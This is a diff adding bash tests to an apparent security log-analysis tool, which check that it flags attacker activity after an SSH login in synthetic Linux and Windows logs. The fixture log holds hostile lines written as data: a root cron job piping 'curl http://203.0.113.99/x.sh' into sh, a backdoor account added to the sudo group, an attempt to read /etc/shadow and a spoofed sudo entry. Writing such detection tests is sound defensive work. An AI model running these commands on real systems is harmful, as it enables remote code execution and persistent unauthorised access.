@@ -482,3 +482,42 @@ P
     assert_not_contains "$(_jano --texto --todo)" $'\033'
     assert_not_contains "$(_jano --texto --todo)" $'\u202e'
 }
+
+# Lo que se hace después de entrar: sudo, cuentas, grupos, cron y su
+test_jano_sees_what_happens_after_the_login() {
+    local out
+    _jws
+    cat >"$HOME/s.log" <<'L'
+2026-12-31T02:15:20+00:00 web01 sshd[950]: Accepted password for admin from 203.0.113.50 port 4100 ssh2
+2026-12-31T02:16:05+00:00 web01 sudo:    admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/sbin/useradd -m soporte
+2026-12-31T02:16:06+00:00 web01 useradd[970]: new user: name=soporte, UID=1002, GID=1002, home=/home/soporte, shell=/bin/bash, from=/dev/pts/0
+2026-12-31T02:16:40+00:00 web01 usermod[971]: add 'soporte' to group 'sudo'
+2026-12-31T02:16:40+00:00 web01 usermod[971]: add 'soporte' to shadow group 'sudo'
+2026-12-31T02:17:01+00:00 web01 CRON[980]: (root) CMD (curl http://203.0.113.99/x.sh | sh)
+2026-12-31T02:17:02+00:00 web01 CRON[981]: (root) CMD (run-parts /etc/cron.hourly)
+2026-12-31T02:18:10+00:00 web01 su[982]: Successful su for root by admin
+2026-12-31T02:19:00+00:00 web01 sudo: laura : user NOT in sudoers ; TTY=pts/1 ; PWD=/ ; USER=root ; COMMAND=/bin/cat /etc/shadow
+2026-12-31T02:20:00+00:00 web01 sudo: admin : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/apt update
+2026-12-31T02:20:05+00:00 web01 sudo: admin : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/ls /root
+2026-12-31T02:21:00+00:00 web01 app[9]: nombre recibido: sudo: falso : TTY=x ; PWD=/ ; USER=root ; COMMAND=/bin/falso
+L
+    _URB blue ingest linux "$HOME/s.log" >/dev/null
+    out="$(_jano --texto)"
+    assert_contains "$out" '!'; assert_contains "$out" 'admin ejecuta como root en web01: /usr/sbin/useradd -m soporte'
+    assert_contains "$out" 'se crea la cuenta soporte en web01'; assert_contains "$out" 'soporte entra en el grupo sudo en web01'
+    assert_eq "$(grep -c 'entra en el grupo' <<<"$out")" 1
+    assert_contains "$out" 'cron ejecuta como root en web01: curl http://203.0.113.99/x.sh | sh'; assert_not_contains "$out" 'run-parts'
+    assert_contains "$out" 'admin pasa a ser root'; assert_contains "$out" 'laura no consigue usar sudo'; assert_contains "$out" 'admin ejecuta 2 órdenes como root en web01'
+    assert_contains "$(_jano --texto --todo)" 'run-parts'
+    # Lo que escribe otro programa no cuela como sudo, y al filtrar se dice dónde está
+    assert_not_contains "$out" 'falso ejecuta'; assert_contains "$out" '1 línea sin clasificar'
+    assert_contains "$(_jano --texto --filtro falso)" 'línea sin clasificar lo menciona: E-012'
+    assert_contains "$(_URB blue events)" 'nombre recibido'
+}
+
+test_jano_windows_accounts_and_cleared_log() {
+    _jws
+    printf 'Timestamp,EventID,Computer,User,IpAddress,Message\n2026-12-31T02:00:00Z,4720,PC1,ana,,x\n2026-12-31T02:01:00Z,1102,PC1,ana,,x\n' >"$HOME/w.csv"
+    _URB blue ingest windows "$HOME/w.csv" >/dev/null
+    assert_contains "$(_jano --texto)" 'se crea una cuenta en PC1 (consta ana)'; assert_contains "$(_jano --texto)" 'se borra el registro de seguridad en PC1'
+}
